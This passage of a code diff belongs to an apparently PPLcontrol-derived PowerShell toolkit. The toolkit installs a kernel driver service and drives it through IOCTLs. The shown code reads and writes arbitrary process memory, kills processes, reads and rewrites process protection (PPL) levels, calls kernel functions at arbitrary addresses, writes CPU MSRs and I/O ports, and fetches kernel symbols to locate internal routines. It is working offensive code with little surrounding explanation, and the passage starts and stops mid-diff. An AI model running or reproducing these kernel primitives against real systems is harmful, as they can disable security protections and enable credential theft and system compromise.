+    }
+
+    # --- Optional: Service load (matches original PPLcontrol behavior) ---
+    if ($LoadService) {
+        $Service = Get-Service -Name $FileName -ErrorAction SilentlyContinue
+        if (!$Service) {
+            sc.exe create $FileName type= kernel start= auto binPath= "C:\windows\system32\$FileName.sys" DisplayName= "KH Service" | Out-Null
+            Start-Service -Name $FileName | Out-Null
+            Start-Sleep -Seconds 1 | Out-Null
+        } elseif ($Service.Status -ne 'Running') {
+            Restart-Service -Name $FileName -Force | Out-Null
+            Start-Sleep -Seconds 1 | Out-Null
+        }
+        $Service = Get-Service -Name $FileName
+        if (!$Service -or $Service.Status -ne 'Running') {
+            Write-Host
+            Write-Warning "Service failed to load ... Safe Exit"
+            Write-Host
+            throw "Failed to load service '$FileName'"
+        }
+    }
+
+    # --- NtCreateFile to open device handle ---
+    $FileHandle       = [IntPtr]::Zero
+    $IoStatusBlock    = Set-IntPtr -Size 16
+    $ObjectAttributes = Set-IntPtr -Size 48 -WriteSizeAtZero
+    $filePath         = "\$Symbolic\$AlternativeName"
+    $ObjectName       = Init-NativeString -Encoding Unicode -Value $filePath
+
+    [Marshal]::WriteIntPtr($ObjectAttributes, 0x10, $ObjectName)
+    [Marshal]::WriteInt32($ObjectAttributes,  0x18, 0x40)  # OBJ_CASE_INSENSITIVE
+
+    $hr = $KHNtApi::NtCreateFile(
+        ([ref]$FileHandle),   # OUT PHANDLE
+        0xC0000000,           # GENERIC_READ | GENERIC_WRITE
+        $ObjectAttributes,    # POBJECT_ATTRIBUTES
+        $IoStatusBlock,       # PIO_STATUS_BLOCK
+        [IntPtr]::Zero,       # AllocationSize
+        0x00,                 # FileAttributes
+        0x03,                 # FILE_SHARE_READ | FILE_SHARE_WRITE
+        0x01,                 # FILE_OPEN (OPEN_EXISTING)
+        0x00,                 # CreateOptions
+        [IntPtr]::Zero,       # EaBuffer
+        0x00                  # EaLength
+    )
+
+    # --- Cleanup temp allocations ---
+    Release-IntPtr -handle $IoStatusBlock
+    Release-IntPtr -handle $ObjectAttributes
+    Release-NativeString -StringPtr $ObjectName
+
+    if ($hr -ne 0) {
+        Write-Warning ("Get-DriverHandle: NtCreateFile failed with NTSTATUS 0x{0:X8} for path '{1}'" -f $hr, $filePath)
+        return [IntPtr]::Zero
+    }
+
+    return $FileHandle
+}
+function Resolve-ExportAddress {
+    [CmdletBinding()]
+    param (
+        [Parameter(Mandatory = $true)]
+        [string]$DllName,
+
+        [Parameter(Mandatory = $true)]
+        [string]$FunctionName,
+
+        [Parameter(Mandatory = $false)]
+        [int]$BytesToRead = 25
+    )
+
+    function Convert-RVAToFileOffset([int]$Rva, [PSObject[]]$SectionHeaders) {
+        foreach ($Section in $SectionHeaders) {
+            if ($Rva -ge $Section.VirtualAddress -and $Rva -lt ($Section.VirtualAddress + $Section.VirtualSize)) {
+                return $Rva - $Section.VirtualAddress + $Section.PointerToRawData
+            }
+        }
+        return $Rva
+    }
+
+    $DllPath = Join-Path -Path $env:windir -ChildPath "System32\$DllName"
+    if (-not (Test-Path $DllPath)) {
+        Write-Error "DLL file not found at: $DllPath"
+        return $null
+    }
+
+    $FileByteArray = [System.IO.File]::ReadAllBytes($DllPath)
+    $Handle = [GCHandle]::Alloc($FileByteArray, 'Pinned')
+    $PEBaseAddr = $Handle.AddrOfPinnedObject()
+
+    try {
+        $DosHeader = [Marshal]::PtrToStructure($PEBaseAddr, [Type] [PE+_IMAGE_DOS_HEADER])
+        $PointerNtHeader = [IntPtr]($PEBaseAddr.ToInt64() + $DosHeader.e_lfanew)
+
+        $NtHeader32 = [Marshal]::PtrToStructure($PointerNtHeader, [Type] [PE+_IMAGE_NT_HEADERS32])
+        $Architecture = $NtHeader32.FileHeader.Machine.ToString()
+        $PEStruct = @{}
+
+        if ($Architecture -eq 'AMD64') {
+            $PEStruct['NT_HEADER'] = [PE+_IMAGE_NT_HEADERS64]
+        } elseif ($Architecture -eq 'I386') {
+            $PEStruct['NT_HEADER'] = [PE+_IMAGE_NT_HEADERS32]
+        } else {
+            Write-Error "Unsupported architecture: $Architecture"
+            return $null
+        }
+
+        $NtHeader = [Marshal]::PtrToStructure($PointerNtHeader, [Type] $PEStruct['NT_HEADER'])
+        $NumSections = $NtHeader.FileHeader.NumberOfSections
+
+        $PointerSectionHeader = [IntPtr] ($PointerNtHeader.ToInt64() + [Marshal]::SizeOf([Type] $PEStruct['NT_HEADER']))
+        $SectionHeaders = New-Object PSObject[]($NumSections)
+        for ($i = 0; $i -lt $NumSections; $i++) {
+            $SectionHeaders[$i] = [Marshal]::PtrToStructure(
+                [IntPtr]($PointerSectionHeader.ToInt64() + ($i * [Marshal]::SizeOf([Type] [PE+_IMAGE_SECTION_HEADER]))),
+                [Type] [PE+_IMAGE_SECTION_HEADER]
+            )
+        }
+
+        if ($NtHeader.OptionalHeader.DataDirectory[0].VirtualAddress -eq 0) {
+            Write-Error "Module does not contain any exports."
+            return $null
+        }
+
+        $ExportDirRVA    = $NtHeader.OptionalHeader.DataDirectory[0].VirtualAddress
+        $ExportDirOffset = Convert-RVAToFileOffset -Rva $ExportDirRVA -SectionHeaders $SectionHeaders
+        $ExportDirectory = [Marshal]::PtrToStructure(
+            [IntPtr]($PEBaseAddr.ToInt64() + $ExportDirOffset),
+            [Type] [PE+_IMAGE_EXPORT_DIRECTORY]
+        )
+
+        $AddressOfNamesOffset        = Convert-RVAToFileOffset -Rva $ExportDirectory.AddressOfNames        -SectionHeaders $SectionHeaders
+        $AddressOfNameOrdinalsOffset = Convert-RVAToFileOffset -Rva $ExportDirectory.AddressOfNameOrdinals -SectionHeaders $SectionHeaders
+        $AddressOfFunctionsOffset    = Convert-RVAToFileOffset -Rva $ExportDirectory.AddressOfFunctions    -SectionHeaders $SectionHeaders
+
+        for ($i = 0; $i -lt $ExportDirectory.NumberOfNames; $i++) {
+            $nameRVA = [Marshal]::ReadInt32([IntPtr]($PEBaseAddr.ToInt64() + $AddressOfNamesOffset + ($i * 4)))
+            $funcNameOffset = Convert-RVAToFileOffset -Rva $nameRVA -SectionHeaders $SectionHeaders
+            $funcName = [Marshal]::PtrToStringAnsi([IntPtr]($PEBaseAddr.ToInt64() + $funcNameOffset))
+
+            if ($funcName -eq $FunctionName) {
+                $ordinal = [Marshal]::ReadInt16([IntPtr]($PEBaseAddr.ToInt64() + $AddressOfNameOrdinalsOffset + ($i * 2)))
+                $funcRVA = [Marshal]::ReadInt32([IntPtr]($PEBaseAddr.ToInt64() + $AddressOfFunctionsOffset + ($ordinal * 4)))
+
+                if ($funcRVA -ge $ExportDirRVA -and $funcRVA -lt ($ExportDirRVA + $NtHeader.OptionalHeader.DataDirectory[0].Size)) {
+                    Write-Error "Function '$FunctionName' is a forwarded export and cannot be read."
+                    return $null
+                }
+
+                $funcFileOffset = Convert-RVAToFileOffset -Rva $funcRVA -SectionHeaders $SectionHeaders
+                if ($funcFileOffset -ge $FileByteArray.Length) {
+                    Write-Error "Function RVA points outside the file."
+                    return $null
+                }
+
+                $bytesAvailable = $FileByteArray.Length - $funcFileOffset
+                if ($BytesToRead -gt $bytesAvailable) {
+                    $BytesToRead = $bytesAvailable
+                    Write-Warning "Reading to end of file ($BytesToRead bytes)."
+                }
+
+                $funcBytes = $FileByteArray[$funcFileOffset..($funcFileOffset + $BytesToRead - 1)]
+                return [PSCustomObject]@{
+                    Name       = $FunctionName
+                    RVA        = $funcRVA
+                    FileOffset = $funcFileOffset
+                    Bytes      = $funcBytes
+                    StaticBase = "0x{0:X}" -f $NtHeader.OptionalHeader.ImageBase
+                }
+            }
+        }
+
+        Write-Error "Function '$FunctionName' not found in DLL."
+        return $null
+    } finally {
+        $Handle.Free()
+    }
+}
+function Resolve-SymbolRva {
+    param (
+        [string]  $BinaryPath     = "C:\Windows\System32\ntoskrnl.exe",
+        [string[]]$FunctionName   = @("MiAllocateVirtualMemory"),
+        [string]  $DownloadFolder = "C:\Symbols"
+    )
+
+    # Phase 1: Parse PE headers using [PE] structs
+    $bytes  = [System.IO.File]::ReadAllBytes($BinaryPath)
+    $pinned = [GCHandle]::Alloc($bytes, [GCHandleType]::Pinned)
+
+    try {
+        $pBase = $pinned.AddrOfPinnedObject()
+
+        $DOS = [Marshal]::PtrToStructure($pBase, [Type][PE+_IMAGE_DOS_HEADER])
+        $NT  = [Marshal]::PtrToStructure(
+            [IntPtr]($pBase.ToInt64() + $DOS.e_lfanew),
+            [Type][PE+_IMAGE_NT_HEADERS64]
+        )
+
+        $ImageBase    = $NT.OptionalHeader.ImageBase
+        $debugDirRVA  = $NT.OptionalHeader.DataDirectory[6].VirtualAddress
+        $debugDirSize = $NT.OptionalHeader.DataDirectory[6].Size
+
+        if ($debugDirRVA -eq 0) { throw "No debug directory in PE." }
+
+        # Build sections array + RVA-to-offset converter
+        $secBase  = $pBase.ToInt64() + $DOS.e_lfanew + [Marshal]::SizeOf([Type][PE+_IMAGE_NT_HEADERS64])
+        $secSize  = [Marshal]::SizeOf([Type][PE+_IMAGE_SECTION_HEADER])
+        $Sections = @(0..($NT.FileHeader.NumberOfSections - 1) | % {
+            [Marshal]::PtrToStructure([IntPtr]($secBase + ($_ * $secSize)), [Type][PE+_IMAGE_SECTION_HEADER])
+        })
+
+        $RvaToOffset = {
+            param([uint32]$Rva)
+            foreach ($s in $Sections) {
+                if ($Rva -ge $s.VirtualAddress -and $Rva -lt ($s.VirtualAddress + $s.SizeOfRawData)) {
+                    return $Rva - $s.VirtualAddress + $s.PointerToRawData
+                }
+            }
+            throw "RVA 0x$($Rva.ToString('X')) not found in any section."
+        }
+
+        # Walk debug directory entries looking for IMAGE_DEBUG_TYPE_CODEVIEW (2)
+        $debugDirFileOffset = & $RvaToOffset $debugDirRVA
+
+        $pdbName = $null
+        $pdbGuid = $null
+        $pdbAge  = 0
+        $dbgEntrySize = [Marshal]::SizeOf([Type][PE+_IMAGE_DEBUG_DIRECTORY])
+        $numEntries   = [int]($debugDirSize / $dbgEntrySize)
+
+        for ($i = 0; $i -lt $numEntries; $i++) {
+            $dbg = [Marshal]::PtrToStructure(
+                [IntPtr]($pBase.ToInt64() + $debugDirFileOffset + ($i * $dbgEntrySize)),
+                [Type][PE+_IMAGE_DEBUG_DIRECTORY]
+            )
+
+            if ($dbg.Type -ne 2) { continue }  # Not CodeView
+
+            # Read RSDS signature at PointerToRawData
+            $pRsds = [IntPtr]($pBase.ToInt64() + $dbg.PointerToRawData)
+            $sig = [Marshal]::PtrToStringAnsi($pRsds, 4)
+
+            if ($sig -ne 'RSDS') { continue }
+
+            # RSDS layout: 4-byte sig | 16-byte GUID | 4-byte Age | null-terminated PDB name
+            $guidBytes = [byte[]]::new(16)
+            [Marshal]::Copy([IntPtr]($pRsds.ToInt64() + 4), $guidBytes, 0, 16)
+            $pdbGuid = (New-Object Guid (, $guidBytes)).ToString("N").ToUpper()
+            $pdbAge  = [uint32][Marshal]::ReadInt32($pRsds, 20)
+
+            $pdbName = Split-Path ([Marshal]::PtrToStringAnsi([IntPtr]($pRsds.ToInt64() + 24))) -Leaf
+            break
+        }
+
+        if (-not $pdbName) { throw "RSDS CodeView record not found in debug directory." }
+
+    } finally {
+        $pinned.Free()
+    }
+
+    # Phase 2: Download PDB if missing
+    $destination = Join-Path $DownloadFolder "$pdbName\$pdbGuid$pdbAge\$pdbName"
+    if (-not (Test-Path $destination)) {
+        Write-Warning "PDB missing locally. Downloading..."
+        New-Item -ItemType Directory -Path (Split-Path $destination) -Force | Out-Null
+        $url = "https://msdl.microsoft.com/download/symbols/$pdbName/$pdbGuid$pdbAge/$pdbName"
+        Invoke-WebRequest -Uri $url -OutFile $destination -UserAgent "Microsoft-Symbol-Server/10.0.0.0"
+    }
+
+    # Phase 3: Resolve symbols via dbghelp
+    $hPseudo = [IntPtr]::new(0xDEAD0000 + (Get-Random -Max 0xFFFF))
+
+    $SIZEOF_SYMBOL_INFO = 88    # sizeof(SYMBOL_INFO) without Name buffer
+    $MAX_SYM_NAME       = 2000  # max symbol name length
+    $BufferSize          = $SIZEOF_SYMBOL_INFO + $MAX_SYM_NAME
+
+    $PdbDir = Split-Path $destination
+    [void]$KHNtApi::SymInitialize($hPseudo, $PdbDir, $false)
+
+    try {
+        $modBase = $KHNtApi::SymLoadModuleEx(
+            $hPseudo, [IntPtr]::Zero, $destination, $null,
+            $ImageBase, [uint32]0, [IntPtr]::Zero, [uint32]0
+        )
+        if ($modBase -eq 0) { throw "Failed to load module in dbghelp." }
+
+        $pSymbolInfo = Set-IntPtr -Size $BufferSize -InitialValue $SIZEOF_SYMBOL_INFO
+        [Marshal]::WriteInt32($pSymbolInfo, 76, $MAX_SYM_NAME)  # MaxNameLen offset
+
+        $results = @{}
+
+        foreach ($name in $FunctionName) {
+            $matched = $KHNtApi::SymFromName($hPseudo, $name, $pSymbolInfo)
+            if ($matched) {
+                $addr = [Marshal]::ReadInt64($pSymbolInfo, 56)   # Address offset
+                $results[$name] = [int64]($addr - $ImageBase)
+            } else {
+                Write-Warning "Symbol not found: $name"
+                $results[$name] = $null
+            }
+        }
+
+        Release-IntPtr -handle $pSymbolInfo -Method HGlobal
+
+    } finally {
+        [void]$KHNtApi::SymCleanup($hPseudo)
+    }
+
+    # Return
+    if ($FunctionName.Count -eq 1) {
+        $val = $results[$FunctionName[0]]
+        if ($null -eq $val) { throw "Function '$($FunctionName[0])' not found." }
+        return $val
+    }
+
+    return $results
+}
+function Format-HexView {
+    [CmdletBinding(DefaultParameterSetName = "ByteArray")]
+    param (
+        # Parameter Set 1: Standard Byte Array Input
+        [Parameter(Mandatory = $true, ValueFromPipeline = $true, ParameterSetName = "ByteArray")]
+        [byte[]]$Data,
+
+        # Parameter Set 2: Direct Unmanaged Pointer Input
+        [Parameter(Mandatory = $true, Position = 0, ParameterSetName = "Pointer")]
+        [IntPtr]$Address,
+
+        [Parameter(Mandatory = $true, Position = 1, ParameterSetName = "Pointer")]
+        [int]$Size,
+
+        [ValidateSet("4x", "8x", "16x")]
+        [string]$Mode = "8x"
+    )
+
+    begin {
+        $fullBuffer = [System.Collections.Generic.List[byte]]::new()
+        $Count = [int]($Mode.Replace("x", ""))
+        
+        if ($PsCmdlet.ParameterSetName -eq "Pointer") {
+            if ($Address -eq [IntPtr]::Zero -or $Size -le 0) {
+                Write-Error "Invalid memory pointer address or size requested."
+                return
+            }
+            $tempArray = [byte[]]::new($Size)
+            [Marshal]::Copy($Address, $tempArray, 0, $Size)
+            $fullBuffer.AddRange($tempArray)
+        }
+    }
+    process {
+        # Validated: Null check keeps 0x00 bytes intact through pipeline unrolling
+        if ($PsCmdlet.ParameterSetName -eq "ByteArray" -and $null -ne $Data) {
+            $fullBuffer.AddRange($Data)
+        }
+    }
+    end {
+        if ($fullBuffer.Count -eq 0) {
+            Write-Warning "Hex view buffer is empty."
+            return
+        }
+
+        Write-Host "--- Total: $($fullBuffer.Count) bytes | Alignment: $Mode ---" -ForegroundColor Cyan
+        
+        for ($i = 0; $i -lt $fullBuffer.Count; $i += $Count) {
+            $remaining = [Math]::Min($Count, $fullBuffer.Count - $i)
+            
+            $hexElements = [string[]]::new($remaining)
+            for ($j = 0; $j -lt $remaining; $j++) {
+                $hexElements[$j] = "{0:X2}" -f $fullBuffer[$i + $j]
+            }
+            
+            $hexPart = $hexElements -join " "
+            "{0:X4} : {1}" -f $i, $hexPart
+        }
+    }
+}
 function Assert-KernelHandle {
     param([Parameter(Mandatory)][IntPtr]$Handle)
     if ($Handle -eq [IntPtr]::Zero) {
@@ -352,7 +1457,7 @@ function Get-KernelModuleInfo {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 272
+    $inOutPtr = Set-IntPtr -Size 272
     try {
         if (-not [string]::IsNullOrEmpty($ModuleName)) {
             $nameBytes = [System.Text.Encoding]::ASCII.GetBytes($ModuleName)
@@ -360,7 +1465,7 @@ function Get-KernelModuleInfo {
             [Marshal]::Copy($nameBytes, 0, $inOutPtr, $copyLen)
         }
 
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222030 -InOutPtr $inOutPtr -InputSize 272 -OutputSize 272
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222030 -InOutPtr $inOutPtr -InputSize 272 -OutputSize 272
         [PSCustomObject]@{
             ModuleName = $ModuleName
             ImageBase  = [Int64][Marshal]::ReadInt64($inOutPtr, 256)
@@ -369,7 +1474,7 @@ function Get-KernelModuleInfo {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -383,9 +1488,9 @@ function Convert-VirtualToPhysicalAddress {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 24 -TypeSize ([Int32], [Int32], [Int64], [Int64]) -Values ($ProcessId, $LockPage, $VirtualAddress, 0)
+    $inOutPtr = Set-IntPtr -Size 24 -TypeSize ([Int32], [Int32], [Int64], [Int64]) -Values ($ProcessId, $LockPage, $VirtualAddress, 0)
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222024 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222024 -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
         $pa     = [Int64][Marshal]::ReadInt64($inOutPtr, 16)
 
         [PSCustomObject]@{
@@ -397,7 +1502,7 @@ function Convert-VirtualToPhysicalAddress {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -413,7 +1518,7 @@ function Invoke-KernelFunctionAtVa {
     if ($Args.Count -gt 12) { throw "IOCTL_CALL_KERNEL_VA supports at most 12 arguments (received $($Args.Count))." }
 
     $argCount = if ($Args) { [Int32]$Args.Count } else { 0 }
-    $inOutPtr = New-IntPtr -Size 120
+    $inOutPtr = Set-IntPtr -Size 120
 
     try {
         [Marshal]::WriteInt64($inOutPtr, 0,  $FunctionVA)
@@ -425,7 +1530,7 @@ function Invoke-KernelFunctionAtVa {
             [Marshal]::WriteInt64($inOutPtr, 16 + ($i * 8), $val)
         }
 
-        $status  = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222034 -InOutPtr $inOutPtr -InputSize 120 -OutputSize 120
+        $status  = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222034 -InOutPtr $inOutPtr -InputSize 120 -OutputSize 120
         $callRet = [Int64][Marshal]::ReadInt64($inOutPtr, 112)
 
         [PSCustomObject]@{
@@ -437,7 +1542,7 @@ function Invoke-KernelFunctionAtVa {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -474,12 +1579,12 @@ function Resolve-PageTableWalk {
     }
 
     $vaInt64  = [BitConverter]::ToInt64([BitConverter]::GetBytes($VA), 0)
-    $inOutPtr = New-IntPtr -Size 80
+    $inOutPtr = Set-IntPtr -Size 80
     try {
         [Marshal]::WriteInt32($inOutPtr, 0, $ProcessID)
         [Marshal]::WriteInt64($inOutPtr, 8, $vaInt64)
 
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22203C -InOutPtr $inOutPtr -InputSize 80 -OutputSize 80
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22203C -InOutPtr $inOutPtr -InputSize 80 -OutputSize 80
 
         $pageSizeBytes = [Marshal]::ReadInt32($inOutPtr, 4)
         $failedCode    = [Marshal]::ReadInt32($inOutPtr, 72)
@@ -515,7 +1620,7 @@ function Resolve-PageTableWalk {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -528,12 +1633,12 @@ function Invoke-Cpuid {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 24
+    $inOutPtr = Set-IntPtr -Size 24
     try {
         [Marshal]::WriteInt32($inOutPtr, 0, $FunctionId)
         [Marshal]::WriteInt32($inOutPtr, 4, $SubFunctionId)
 
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22205C -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22205C -InOutPtr $inOutPtr -InputSize 24 -OutputSize 24
 
         [PSCustomObject]@{
             FunctionId    = $FunctionId
@@ -546,7 +1651,7 @@ function Invoke-Cpuid {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 #endregion
@@ -563,8 +1668,8 @@ function Read-ProcessMemory {
     )
     Assert-KernelHandle $Handle
 
-    $localRecvBuf = New-IntPtr -Size $Size
-    $inOutPtr     = New-IntPtr -Size 40 -TypeSize ([Int32], [Int32], [Int64], [Int64], [Int64], [Int64]) -Values (
+    $localRecvBuf = Set-IntPtr -Size $Size
+    $inOutPtr     = Set-IntPtr -Size 40 -TypeSize ([Int32], [Int32], [Int64], [Int64], [Int64], [Int64]) -Values (
         $ProcessId,
         0,
         $TargetAddress,
@@ -573,7 +1678,7 @@ function Read-ProcessMemory {
         0
     )
     try {
-        $status    = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222018 -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
+        $status    = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222018 -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
         $bytesRead = [Int64][Marshal]::ReadInt64($inOutPtr, 32)
         $copied    = @()
 
@@ -595,8 +1700,8 @@ function Read-ProcessMemory {
         }
     }
     finally {
-        Free-IntPtr $localRecvBuf -Method Auto
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $localRecvBuf -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 function Write-ProcessMemory {
@@ -609,8 +1714,8 @@ function Write-ProcessMemory {
     Assert-KernelHandle $Handle
     if ($Bytes.Length -eq 0) { throw "Bytes array cannot be empty." }
 
-    $srcBuf   = New-IntPtr -Size $Bytes.Length
-    $inOutPtr = New-IntPtr -Size 40 -TypeSize ([Int32], [Int32], [Int64], [Int64], [Int64], [Int64]) -Values (
+    $srcBuf   = Set-IntPtr -Size $Bytes.Length
+    $inOutPtr = Set-IntPtr -Size 40 -TypeSize ([Int32], [Int32], [Int64], [Int64], [Int64], [Int64]) -Values (
         $ProcessId,
         0,
         $TargetAddress,
@@ -620,7 +1725,7 @@ function Write-ProcessMemory {
     )
     try {
         [Marshal]::Copy($Bytes, 0, $srcBuf, $Bytes.Length)
-        $status       = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222050 -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
+        $status       = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222050 -InOutPtr $inOutPtr -InputSize 40 -OutputSize 40
         $bytesWritten = [Int64][Marshal]::ReadInt64($inOutPtr, 32)
 
         [PSCustomObject]@{
@@ -631,8 +1736,8 @@ function Write-ProcessMemory {
         }
     }
     finally {
-        Free-IntPtr $srcBuf -Method Auto
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $srcBuf -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -645,9 +1750,9 @@ function Stop-TargetProcess {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 8 -TypeSize ([Int32], [Int32]) -Values ($ProcessId, $ExitStatus)
+    $inOutPtr = Set-IntPtr -Size 8 -TypeSize ([Int32], [Int32]) -Values ($ProcessId, $ExitStatus)
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222014 -InOutPtr $inOutPtr -InputSize 8 -OutputSize 0
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222014 -InOutPtr $inOutPtr -InputSize 8 -OutputSize 0
         [PSCustomObject]@{
             ProcessId  = $ProcessId
             ExitStatus = $ExitStatus
@@ -655,7 +1760,7 @@ function Stop-TargetProcess {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -667,9 +1772,9 @@ function Get-ProcessEprocess {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 16 -TypeSize ([Int32], [Int32], [Int64]) -Values ($ProcessId, 0, 0)
+    $inOutPtr = Set-IntPtr -Size 16 -TypeSize ([Int32], [Int32], [Int64]) -Values ($ProcessId, 0, 0)
     try {
-        $status   = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222038 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 16
+        $status   = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222038 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 16
         $eprocess = [Int64][Marshal]::ReadInt64($inOutPtr, 8)
 
         [PSCustomObject]@{
@@ -679,7 +1784,7 @@ function Get-ProcessEprocess {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -715,7 +1820,7 @@ function Get-ProcessProtection {
 
     $protByte = 0
     try { $protByte = [Marshal]::ReadByte([IntPtr]$readResult.AllocatedUserPtr) }
-    finally { Free-IntPtr ([IntPtr]$readResult.AllocatedUserPtr) -Method NtHandle }
+    finally { Release-IntPtr ([IntPtr]$readResult.AllocatedUserPtr) -Method NtHandle }
 
     $signerInt = ($protByte -shr 4) -band 0x0F
     $typeInt   = $protByte -band 0x0F
@@ -766,7 +1871,7 @@ function Set-ProcessProtection {
 
     $origByte = 0
     try { $origByte = [Marshal]::ReadByte([IntPtr]$readResult.AllocatedUserPtr) }
-    finally { Free-IntPtr ([IntPtr]$readResult.AllocatedUserPtr) -Method NtHandle }
+    finally { Release-IntPtr ([IntPtr]$readResult.AllocatedUserPtr) -Method NtHandle }
 
     $newByte = [byte](($signerInt -shl 4) -bor $typeInt)
 
@@ -803,9 +1908,9 @@ function Read-IoPort {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 8 -TypeSize ([Int16], [Byte], [Byte], [Int32]) -Values ($Port, $Width, 0, 0)
+    $inOutPtr = Set-IntPtr -Size 8 -TypeSize ([Int16], [Byte], [Byte], [Int32]) -Values ($Port, $Width, 0, 0)
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22201C -InOutPtr $inOutPtr -InputSize 8 -OutputSize 8
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x22201C -InOutPtr $inOutPtr -InputSize 8 -OutputSize 8
         $val    = [Int32][Marshal]::ReadInt32($inOutPtr, 4)
 
         [PSCustomObject]@{
@@ -816,7 +1921,7 @@ function Read-IoPort {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -830,9 +1935,9 @@ function Write-IoPort {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 8 -TypeSize ([Int16], [Byte], [Byte], [Int32]) -Values ($Port, $Width, 0, $Value)
+    $inOutPtr = Set-IntPtr -Size 8 -TypeSize ([Int16], [Byte], [Byte], [Int32]) -Values ($Port, $Width, 0, $Value)
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222020 -InOutPtr $inOutPtr -InputSize 8 -OutputSize 0
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222020 -InOutPtr $inOutPtr -InputSize 8 -OutputSize 0
         [PSCustomObject]@{
             Port   = $Port
             Width  = $Width
@@ -841,7 +1946,7 @@ function Write-IoPort {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -854,9 +1959,9 @@ function Read-CpuMsr {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 16 -TypeSize ([Int32], [Int32], [Int64]) -Values ($MsrIndex, $CoreIndex, 0)
+    $inOutPtr = Set-IntPtr -Size 16 -TypeSize ([Int32], [Int32], [Int64]) -Values ($MsrIndex, $CoreIndex, 0)
     try {
-        $status = Invoke-IoctlCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222028 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 16
+        $status = Invoke-DriveCall -Mode 1 -FileHandle $Handle -IoCtrlCode 0x222028 -InOutPtr $inOutPtr -InputSize 16 -OutputSize 16
         $val    = [Int64][Marshal]::ReadInt64($inOutPtr, 8)
 
         [PSCustomObject]@{
@@ -867,7 +1972,7 @@ function Read-CpuMsr {
         }
     }
     finally {
-        Free-IntPtr $inOutPtr -Method Auto
+        Release-IntPtr $inOutPtr -Method Auto
     }
 }
 
@@ -881,9 +1986,9 @@ function Write-CpuMsr {
     )
     Assert-KernelHandle $Handle
 
-    $inOutPtr = New-IntPtr -Size 16 -TypeSize ([Int32], [Int32], [Int64]) -Values ($MsrIndex, $CoreIndex, $Value)
+    $inOutPtr = Set-IntPtr -Size 16 -TypeSize ([Int32], [Int32], [Int64]) -Values ($MsrIndex, $CoreIndex, $Value)
     try {
